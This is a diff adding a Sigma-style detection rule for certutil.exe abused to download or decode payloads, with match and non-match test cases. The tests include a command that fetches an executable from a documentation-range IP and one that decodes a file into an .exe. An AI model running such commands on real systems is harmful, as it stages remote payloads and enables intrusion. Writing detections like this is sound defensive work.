@@ -1,0 +1,22 @@
+id: DF-004
+title: Certutil used to download or decode files
+description: certutil.exe fetching from a URL or decoding a payload, a living-off-the-land download technique.
+level: high
+tags: [attack.command_and_control, attack.t1105, attack.defense_evasion, attack.t1140]
+logsource: {category: process_creation}
+detection:
+  selection_img:
+    Image|endswith: '\certutil.exe'
+  selection_download:
+    CommandLine|contains|all: ['-urlcache', 'http']
+  selection_decode:
+    CommandLine|contains: ['-decode', '-decodehex']
+  condition: selection_img and (selection_download or selection_decode)
+falsepositives: [Rare admin use of certutil -decode.]
+tests:
+  should_match:
+    - {EventID: 1, Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -urlcache -split -f http://203.0.113.9/p.exe p.exe'}
+    - {EventID: 1, Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -decode in.txt out.exe'}
+  should_not_match:
+    - {EventID: 1, Image: 'C:\Windows\System32\certutil.exe', CommandLine: 'certutil -store my'}
+    - {EventID: 1, Image: 'C:\Windows\System32\curl.exe', CommandLine: 'curl -urlcache http://x'}
